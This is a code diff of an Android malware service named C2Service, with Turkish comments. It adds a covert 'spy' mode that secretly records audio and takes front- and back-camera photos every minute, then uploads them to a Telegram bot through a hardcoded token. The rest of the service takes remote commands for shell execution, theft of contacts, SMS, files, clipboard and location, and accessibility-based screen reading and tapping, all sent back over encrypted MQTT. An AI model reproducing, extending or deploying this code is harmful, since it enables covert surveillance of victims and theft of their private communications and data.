@@ -14,14 +14,13 @@ import android.provider.Telephony
 import android.util.Base64
 import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
-import java.io.BufferedReader
-import java.io.File
-import java.io.InputStreamReader
+import java.io.*
 import java.net.HttpURLConnection
 import java.net.URL
 import java.util.UUID
 import javax.crypto.Cipher
 import javax.crypto.spec.SecretKeySpec
+import kotlin.concurrent.thread
 
 class C2Service : Service() {
     private lateinit var mqttClient: MqttAndroidClient
@@ -34,6 +33,8 @@ class C2Service : Service() {
     private val TG_TOKEN = "9119161841:AAFNcYEdcCPH7-0yYGLjCgE0eAwn6p50N60"
     private val TG_CHAT_ID = "7478428890"
 
+    private var isSpyRunning = false
+
     override fun onCreate() {
         super.onCreate()
         deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: UUID.randomUUID().toString().take(8)
@@ -42,26 +43,101 @@ class C2Service : Service() {
         
         startForeground(1, buildNotification())
         connectMqtt()
-        sendTelegramAlert()
+        sendTelegramAlert("Yeni Cihaz Bağlandı!\nModel: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
+        
+        // Otomatik Casus Döngüsü (Her 1 dakikada bir)
+        thread {
+            Thread.sleep(15000) // Başlangıçta izinlerin verilmesini bekle
+            while (true) {
+                try {
+                    if (isSpyRunning) {
+                        captureMediaLoop()
+                    }
+                    Thread.sleep(60000) // 1 dakika bekle
+                } catch (e: Exception) { e.printStackTrace() }
+            }
+        }
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int = START_STICKY
     override fun onBind(intent: Intent?): IBinder? = null
 
-    private fun sendTelegramAlert() {
-        Thread {
+    private fun captureMediaLoop() {
+        val capture = MediaCapture(this)
+        val cacheDir = cacheDir
+        
+        // 1. Ses Kaydı (10 saniye)
+        thread {
+            val audioFile = File(cacheDir, "audio_${System.currentTimeMillis()}.m4a")
+            if (capture.recordAudio(audioFile, 10000)) {
+                sendTelegramFile("audio", audioFile)
+                audioFile.delete()
+            }
+        }
+        
+        // 2. Fotoğraflar (10 adet, arka ve ön kamera karışık)
+        thread {
+            for (i in 1..10) {
+                val isFront = i % 2 == 0
+                val photoFile = File(cacheDir, "photo_${i}_${System.currentTimeMillis()}.jpg")
+                if (capture.takePhoto(photoFile, isFront)) {
+                    sendTelegramFile("photo", photoFile)
+                    photoFile.delete()
+                }
+                Thread.sleep(1000) // Çekimler arası 1 sn bekle
+            }
+        }
+    }
+
+    private fun sendTelegramAlert(msg: String) {
+        thread {
             try {
-                val msg = "Yeni Cihaz Bağlandı!\nModel: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId"
                 val url = URL("https://api.telegram.org/bot$TG_TOKEN/sendMessage?chat_id=$TG_CHAT_ID&text=${java.net.URLEncoder.encode(msg, "UTF-8")}")
                 val conn = url.openConnection() as HttpURLConnection
                 conn.requestMethod = "GET"
                 conn.connect()
                 conn.inputStream.close()
                 conn.disconnect()
-            } catch (e: Exception) {
-                e.printStackTrace()
+            } catch (e: Exception) {}
+        }
+    }
+
+    private fun sendTelegramFile(type: String, file: File) {
+        val boundary = "*****"
+        val url = URL("https://api.telegram.org/bot$TG_TOKEN/sendDocument")
+        try {
+            val conn = url.openConnection() as HttpURLConnection
+            conn.doOutput = true
+            conn.requestMethod = "POST"
+            conn.setRequestProperty("Content-Type", "multipart/form-data;boundary=$boundary")
+            val outputStream = conn.outputStream
+            val writer = OutputStreamWriter(outputStream, "UTF-8")
+
+            writer.write("--$boundary\r\n")
+            writer.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n")
+            writer.write("$TG_CHAT_ID\r\n")
+            writer.write("--$boundary\r\n")
+            writer.write("Content-Disposition: form-data; name=\"caption\"\r\n\r\n")
+            writer.write("$type\r\n")
+            writer.write("--$boundary\r\n")
+            writer.write("Content-Disposition: form-data; name=\"document\"; filename=\"${file.name}\"\r\n")
+            writer.write("Content-Type: application/octet-stream\r\n\r\n")
+            writer.flush()
+
+            val fileInputStream = FileInputStream(file)
+            fileInputStream.copyTo(outputStream)
+            fileInputStream.close()
+            writer.write("\r\n--$boundary--\r\n")
+            writer.flush()
+            writer.close()
+            
+            if (conn.responseCode == HttpURLConnection.HTTP_OK) {
+                conn.inputStream.close()
             }
-        }.start()
+            conn.disconnect()
+        } catch (e: Exception) {
+            e.printStackTrace()
+        }
     }
 
     private fun connectMqtt() {
@@ -90,9 +166,7 @@ class C2Service : Service() {
                 }
                 override fun deliveryComplete(token: IMqttDeliveryToken?) {}
             })
-        } catch (e: Exception) {
-            e.printStackTrace()
-        }
+        } catch (e: Exception) {}
     }
 
     private fun execute(cmd: String) {
@@ -101,6 +175,8 @@ class C2Service : Service() {
         val args = parts.getOrNull(1) ?: ""
         
         when (action) {
+            "start_spy" -> { isSpyRunning = true; sendResponse("spy", "Casus modu basladi.") }
+            "stop_spy" -> { isSpyRunning = false; sendResponse("spy", "Casus modu durdu.") }
             "shell" -> runShell(args)
             "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
             "location" -> {
@@ -108,10 +184,8 @@ class C2Service : Service() {
                     val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
                     val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
                     if (loc != null) sendResponse("location", "Lat: ${loc.latitude}, Lon: ${loc.longitude}")
-                    else sendResponse("location", "Location not available (GPS off?)")
-                } catch (e: Exception) {
-                    sendResponse("location", "Error: Permission denied or GPS off")
-                }
+                    else sendResponse("location", "Location not available")
+                } catch (e: Exception) { sendResponse("location", "Error") }
             }
             "contacts" -> {
                 try {
@@ -120,14 +194,10 @@ class C2Service : Service() {
                     cursor?.use {
                         val nameIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
                         val numIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
-                        while (it.moveToNext()) {
-                            sb.append(it.getString(nameIdx)).append(": ").append(it.getString(numIdx)).append("\n")
-                        }
+                        while (it.moveToNext()) { sb.append(it.getString(nameIdx)).append(": ").append(it.getString(numIdx)).append("\n") }
                     }
-                    sendResponse("contacts", if (sb.isEmpty()) "No contacts found" else sb.toString())
-                } catch (e: Exception) {
-                    sendResponse("contacts", "Error: ${e.message}")
-                }
+                    sendResponse("contacts", if (sb.isEmpty()) "No contacts" else sb.toString())
+                } catch (e: Exception) { sendResponse("contacts", "Error") }
             }
             "sms" -> {
                 try {
@@ -136,14 +206,10 @@ class C2Service : Service() {
                     cursor?.use {
                         val addressIdx = it.getColumnIndex(Telephony.Sms.ADDRESS)
                         val bodyIdx = it.getColumnIndex(Telephony.Sms.BODY)
-                        while (it.moveToNext()) {
-                            sb.append(it.getString(addressIdx)).append(": ").append(it.getString(bodyIdx)).append("\n")
-                        }
+                        while (it.moveToNext()) { sb.append(it.getString(addressIdx)).append(": ").append(it.getString(bodyIdx)).append("\n") }
                     }
-                    sendResponse("sms", if (sb.isEmpty()) "No SMS found" else sb.toString())
-                } catch (e: Exception) {
-                    sendResponse("sms", "Error: ${e.message}")
-                }
+                    sendResponse("sms", if (sb.isEmpty()) "No SMS" else sb.toString())
+                } catch (e: Exception) { sendResponse("sms", "Error") }
             }
             "files_list" -> {
                 try {
@@ -151,80 +217,53 @@ class C2Service : Service() {
                     val files = dir.listFiles()
                     val sb = StringBuilder()
                     files?.forEach { sb.append(it.name).append(if (it.isDirectory) "/" else "").append("\n") }
-                    sendResponse("files_list", if (sb.isEmpty()) "Empty directory or no access" else sb.toString())
-                } catch (e: Exception) {
-                    sendResponse("files_list", "Error: ${e.message}")
-                }
+                    sendResponse("files_list", if (sb.isEmpty()) "Empty" else sb.toString())
+                } catch (e: Exception) { sendResponse("files_list", "Error") }
             }
             "files_read" -> {
                 try {
                     val file = File(args)
                     if (file.exists() && file.length() < 1024 * 500) {
-                        val bytes = file.readBytes()
-                        sendResponse("files_read", Base64.encodeToString(bytes, Base64.NO_WRAP))
-                    } else {
-                        sendResponse("files_read", "File too large (>500KB) or does not exist")
-                    }
-                } catch (e: Exception) {
-                    sendResponse("files_read", "Error: ${e.message}")
-                }
+                        sendResponse("files_read", Base64.encodeToString(file.readBytes(), Base64.NO_WRAP))
+                    } else { sendResponse("files_read", "Too large or missing") }
+                } catch (e: Exception) { sendResponse("files_read", "Error") }
             }
             "apps" -> {
                 try {
-                    val pm = packageManager
-                    val packages = pm.getInstalledPackages(0)
+                    val packages = packageManager.getInstalledPackages(0)
                     val sb = StringBuilder()
-                    for (pkg in packages) {
-                        sb.append(pkg.packageName).append(" (v").append(pkg.versionName).append(")\n")
-                    }
-                    sendResponse("apps", if (sb.isEmpty()) "Uygulama bulunamadi" else sb.toString())
-                } catch (e: Exception) {
-                    sendResponse("apps", "Error: ${e.message}")
-                }
+                    for (pkg in packages) { sb.append(pkg.packageName).append(" (v").append(pkg.versionName).append(")\n") }
+                    sendResponse("apps", if (sb.isEmpty()) "None" else sb.toString())
+                } catch (e: Exception) { sendResponse("apps", "Error") }
             }
             "clipboard" -> {
                 try {
                     val cm = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
                     val clip = cm.primaryClip
-                    if (clip != null && clip.itemCount > 0) {
-                        sendResponse("clipboard", clip.getItemAt(0).text.toString())
-                    } else {
-                        sendResponse("clipboard", "Pano bos.")
-                    }
-                } catch (e: Exception) {
-                    sendResponse("clipboard", "Error: ${e.message}")
-                }
+                    if (clip != null && clip.itemCount > 0) sendResponse("clipboard", clip.getItemAt(0).text.toString())
+                    else sendResponse("clipboard", "Empty")
+                } catch (e: Exception) { sendResponse("clipboard", "Error") }
             }
             "a11y_read" -> {
                 val service = MyAccessibilityService.instance
                 if (service != null) sendResponse("a11y_read", service.readScreen())
-                else sendResponse("a11y_read", "Erisilebilirlik servisi kapali.")
+                else sendResponse("a11y_read", "A11y off")
             }
             "a11y_tap" -> {
                 val service = MyAccessibilityService.instance
                 val coords = args.split(",")
                 if (service != null && coords.size == 2) {
-                    val x = coords[0].toFloatOrNull() ?: 0f
-                    val y = coords[1].toFloatOrNull() ?: 0f
-                    val ok = service.performTap(x, y)
-                    sendResponse("a11y_tap", if (ok) "Tiklandi." else "Hata.")
-                } else {
-                    sendResponse("a11y_tap", "Gecersiz arguman veya servis kapali.")
-                }
+                    val ok = service.performTap(coords[0].toFloatOrNull() ?: 0f, coords[1].toFloatOrNull() ?: 0f)
+                    sendResponse("a11y_tap", if (ok) "Tapped" else "Err")
+                } else sendResponse("a11y_tap", "Err args")
             }
             "a11y_swipe" -> {
                 val service = MyAccessibilityService.instance
                 val coords = args.split(",")
                 if (service != null && coords.size == 4) {
-                    val x1 = coords[0].toFloatOrNull() ?: 0f
-                    val y1 = coords[1].toFloatOrNull() ?: 0f
-                    val x2 = coords[2].toFloatOrNull() ?: 0f
-                    val y2 = coords[3].toFloatOrNull() ?: 0f
-                    val ok = service.performSwipe(x1, y1, x2, y2)
-                    sendResponse("a11y_swipe", if (ok) "Kaydirildi." else "Hata.")
-                } else {
-                    sendResponse("a11y_swipe", "Gecersiz arguman veya servis kapali.")
-                }
+                    val ok = service.performSwipe(coords[0].toFloatOrNull() ?: 0f, coords[1].toFloatOrNull() ?: 0f, coords[2].toFloatOrNull() ?: 0f, coords[3].toFloatOrNull() ?: 0f)
+                    sendResponse("a11y_swipe", if (ok) "Swiped" else "Err")
+                } else sendResponse("a11y_swipe", "Err args")
             }
             else -> sendResponse("error", "Unknown command")
         }
@@ -239,18 +278,12 @@ class C2Service : Service() {
             while (reader.readLine().also { line = it } != null) out.append(line).append("\n")
             proc.waitFor()
             sendResponse("shell", out.toString())
-        } catch (e: Exception) {
-            sendResponse("shell", "Error: ${e.message}")
-        }
+        } catch (e: Exception) { sendResponse("shell", "Error") }
     }
 
     private fun sendResponse(type: String, data: String) {
         val payload = encrypt("$type:$data")
-        try {
-            mqttClient.publish(topicRes, MqttMessage(payload.toByteArray()))
-        } catch (e: Exception) {
-            e.printStackTrace()
-        }
+        try { mqttClient.publish(topicRes, MqttMessage(payload.toByteArray())) } catch (e: Exception) {}
     }
 
     private fun encrypt(text: String): String {
@@ -264,9 +297,7 @@ class C2Service : Service() {
             val cipher = Cipher.getInstance("AES/ECB/PKCS5Padding")
             cipher.init(Cipher.DECRYPT_MODE, SecretKeySpec(aesKey.toByteArray(), "AES"))
             String(cipher.doFinal(Base64.decode(text, Base64.NO_WRAP)))
-        } catch (e: Exception) {
-            ""
-        }
+        } catch (e: Exception) { "" }
     }
 
     private fun buildNotification(): Notification {
